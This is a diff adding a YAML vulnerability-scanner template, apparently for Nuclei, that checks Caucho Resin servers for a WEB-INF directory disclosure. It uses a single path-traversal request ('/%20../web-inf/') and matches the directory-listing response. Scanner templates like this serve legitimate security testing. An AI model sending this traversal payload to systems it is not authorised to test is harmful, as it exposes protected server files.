@@ -1,0 +1,24 @@
+id: resin-cnnvd-200705-315
+info:
+  name: Caucho Resin Information Disclosure
+  severity: high
+  tags:
+  - resin
+  - caucho
+  - lfr
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/%20../web-inf/'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - / ../web-inf/
+    - Directory of /
